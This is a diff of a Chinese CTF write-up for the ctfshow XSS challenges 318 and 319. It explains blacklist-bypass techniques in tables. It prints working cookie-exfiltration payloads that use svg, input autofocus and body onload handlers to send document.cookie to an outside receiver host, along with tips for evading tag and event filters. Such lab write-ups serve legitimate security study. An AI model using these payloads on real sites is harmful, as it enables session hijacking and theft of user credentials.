@@ -5456,10 +5456,58 @@ http://127.0.0.1 / target.php ? key=ctfshow_bot_key
 
 
 ## 318
-< svg onload=alert(1)>    ---- 可以不加</ svg>
-< svg onload="new Image().src='//firefly.xiyue-chao.com/hook-x7k2?c='+document.cookie">
-用 `new Image()` 而不是 `location.href`，理由是**不跳转页面**，bot 还留在原页面，不会中断后续操作。
+
+### 1.为什么轮到 svg
+
+`<script>` 前两题就被过滤了，`<img>` 在 319 也证明被拦，那就换一个"自带加载事件、又不在黑名单里"的标签。svg 正好两个条件都满足。
+
+```
+<svg onload=alert(1)>
+```
+
+弹了。`</svg>` 可以不加，浏览器自己会补闭合——过滤只认开始标签的时候，这种省法有时候还能少挨一条规则。
+
 ![alt text](image-110.png)
+
+### 2.payload 与每一段的作用
+
+```
+<svg onload="new Image().src='//firefly.xiyue-chao.com/hook-x7k2?c='+document.cookie">
+```
+
+拆开看：
+
+| 部分 | 作用 |
+| --- | --- |
+| `<svg>` | 一个自带 `load` 事件的标签，浏览器解析完这个元素就触发 |
+| `onload="..."` | 元素加载完成时执行的 JS，这里就是"代码入口" |
+| `new Image()` | 在内存里造一个游离的 `<img>` 对象，不上屏、不占位置 |
+| `.src=...` | 给它赋值，浏览器立刻发一次 GET |
+| `//firefly.xiyue-chao.com/hook-x7k2` | 我的接收端，`//` 是协议相对地址，页面是 http 就跟着走 http |
+| `?c=` | 参数名，接收端按 `c` 取值 |
+| `+document.cookie` | 把当前域的 cookie 拼到 URL 后面 |
+
+一句话：**svg 负责"什么时候跑"，new Image() 负责"把数据送出去"**，两件事是分开的。
+
+### 3.为什么不用 `location.href`
+
+| 写法 | 结果 |
+| --- | --- |
+| `location.href='//hook?c='+document.cookie` | 页面直接跳走，bot 离开靶机 |
+| `new Image().src='//hook?c='+document.cookie` | 只发一个请求，页面原地不动 |
+
+盲打时 bot 抢到的页面往往只有几秒，跳走等于把后续所有操作（读别的页面、改密码、再打一发）全断掉。所以能 `new Image()` 就别用 `location`。
+
+### 4.svg 的 onload 和 img 的 onload 不是一回事
+
+- `img` 的 `onload`：图片**真的下载成功**才触发，要等网络；
+- `svg` 的 `onload`：元素**解析完成**就触发，不依赖任何外部资源。
+
+这就是 svg 在"图片被拦、外域又慢"的环境里更顺手的原因——它根本不需要等一张图下来。
+
+### 5.简记
+
+<font color="red">svg 的价值是"零网络依赖的 onload"，`new Image()` 的价值是"只发请求、不跳页"，两个拼起来才是这条 payload。</font>
 
 
 
@@ -5467,15 +5515,19 @@ http://127.0.0.1 / target.php ? key=ctfshow_bot_key
 
 ![alt text](image-111.png)
 
-这题和 317 一个思路：`<script>` 被过滤，`<img>` 也不让用。我最先试的就是最基础那句
+### 1.先试什么
+
+`<script>` 和前面一样被过滤，`<img>` 我又试了一次最基础那句：
 
 ```
 <img src=x onerror=alert(1)>
 ```
 
-提交上去页面一点动静都没有，连弹窗都不弹，说明黑名单里明确有 `img`（大概率把 `onerror` 一起拦了）。这是**被过滤**，不是外带地址写错——真要是地址的问题，`alert(1)` 也该弹。
+提交上去一点动静都没有，连弹窗都不弹，说明黑名单里明确有 `img`（大概率把 `onerror` 一起拦了）。这是**被过滤**，不是外带地址写错——真要是地址的问题，`alert(1)` 也该弹。
 
-但下面这两句都能过，cookie 和 flag 都回来了：
+### 2.payload 与每一段的作用
+
+换掉标签和事件，下面两条都能过，cookie 和 flag 都回来了：
 
 ```
 <input autofocus onfocus="new Image().src='//firefly.xiyue-chao.com/hook-x7k2?c='+document.cookie">
@@ -5483,15 +5535,31 @@ http://127.0.0.1 / target.php ? key=ctfshow_bot_key
 <body onload="new Image().src='//firefly.xiyue-chao.com/hook-x7k2?c='+document.cookie">
 ```
 
-关键是它们**一个 img 标签都不带**：`new Image()` 是 JS 里的构造器，字母是 `Image`，而黑名单匹配的是 `img` 这个标签名，一个字母都对不上；`onfocus`、`onload` 也不在名单里。
+两条的后半段一模一样，只差"挂在哪个标签、靠哪个事件"：
 
-#### 1.`<input autofocus onfocus>` 为什么能成
+表格
+
+| 部分 | 作用 |
+| --- | --- |
+| `<input>` / `<body>` | 换一个自带事件、又不在黑名单里的标签 |
+| `autofocus` | 让浏览器自动把焦点交给它，不用人点 |
+| `onfocus="..."` | 一拿到焦点就执行 |
+| `onload="..."` | 文档加载完执行 |
+| `new Image()` | 内存里造一个游离的 img 对象，不上屏 |
+| `.src=...` | 给它赋值，浏览器立刻发一次 GET |
+| `//firefly.xiyue-chao.com/hook-x7k2` | 我的接收端，`//` 是协议相对地址 |
+| `?c=` | 参数名，接收端按 `c` 取值 |
+| `+document.cookie` | 把当前域的 cookie 拼到地址后面 |
+
+一句话：**前半段决定"什么时候跑"，`new Image()` 那半段决定"数据怎么出去"**，两件事是分开的。
+
+### 3.为什么 `<input autofocus onfocus>` 能成
 
 `autofocus` 是浏览器自己的行为：元素一插进文档，浏览器立刻把焦点给它；焦点一变就触发 `focus`，`onfocus` 里的代码当场执行。
 
 它不等网络、不等 load、也不等用户点，**解析到这个标签就跑**，这是盲打里最稳的一类。
 
-#### 2.`<body onload>` 为什么也能成（这个最容易懵）
+### 4.为什么 `<body onload>` 也能成（这个最容易懵）
 
 页面上本来就有 body，我这段 payload 是被拼在 `<div>` 里面的，等于文档里出现了第二个 `<body>`。HTML 解析器遇到重复的 body **不会新建元素**，而是把新标签上的属性**合并**进已有的那个 body（已经有的同名属性不覆盖）。
 
@@ -5499,7 +5567,9 @@ http://127.0.0.1 / target.php ? key=ctfshow_bot_key
 
 挂上去的时候文档还在解析，`load` 事件还没到；等 layui 那些 css/js 都加载完，`load` 一触发就执行。而且 headless 的 bot 打开页面默认就是等 load，等于它一定会等到这一刻，反而比 onfocus 更"守时"。
 
-#### 3.两个放一起比
+### 5.两个放一起比
+
+表格
 
 | 写法 | 什么时候跑 | 靠什么 | 风险 |
 | --- | --- | --- | --- |
@@ -5508,13 +5578,13 @@ http://127.0.0.1 / target.php ? key=ctfshow_bot_key
 
 一个"早"，一个"晚但稳"，都能赶在 bot 关页面之前跑完。
 
-#### 4.`<img>` 被拦之后怎么换
+### 6.`<img>` 被拦之后怎么换
 
 1. **先用 `alert(1)` 确认**：`<img src=x onerror=alert(1)>` 不弹，就说明是过滤，别再折腾外带地址；
 2. **看返回的 HTML**：`img` 标签被整个删掉，还是标签在、`onerror` 被删，决定你是要换标签还是换事件；
 3. **换标签**：`svg`、`input`、`details` 这些不带 img 的；
 4. **换事件**：`onfocus`（配 autofocus）、`ontoggle`、`onanimationstart`，触发条件一样是零交互。
 
-#### 5.简记
+### 7.简记
 
 <font color="red">`<img>` 是被黑名单直接拦死的，别再怀疑地址；绕法是换掉"标签和事件名"——`new Image()` 不含 `img`，`onfocus` 不在名单里，`<input autofocus>` 解析到就跑，`<body onload>` 靠属性合并等 load 触发，两个都不靠用户点。</font>
